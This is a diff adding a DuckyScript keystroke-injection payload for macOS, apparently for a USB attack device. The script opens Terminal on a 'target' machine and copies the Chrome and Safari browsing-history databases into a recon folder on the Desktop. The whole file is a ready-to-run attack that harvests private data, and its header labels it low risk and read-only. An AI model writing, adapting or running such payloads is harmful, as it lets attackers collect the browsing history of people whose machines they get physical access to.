@@ -1,0 +1,16 @@
+REM TITLE: Copies Chrome and Safari history databases to ~/Desktop/loki-recon and opens the folder
+REM OS: macOS
+REM RISK: low - read only
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-recon
+STRINGLN cp "$HOME/Library/Application Support/Google/Chrome/Default/History" ~/Desktop/loki-recon/chrome-history.db 2>/dev/null
+STRINGLN cp "$HOME/Library/Safari/History.db" ~/Desktop/loki-recon/safari-history.db 2>/dev/null
+STRINGLN cp "$HOME/Library/Containers/com.apple.Safari/Data/Library/Safari/History.db" ~/Desktop/loki-recon/safari-history.db 2>/dev/null
+STRINGLN open ~/Desktop/loki-recon
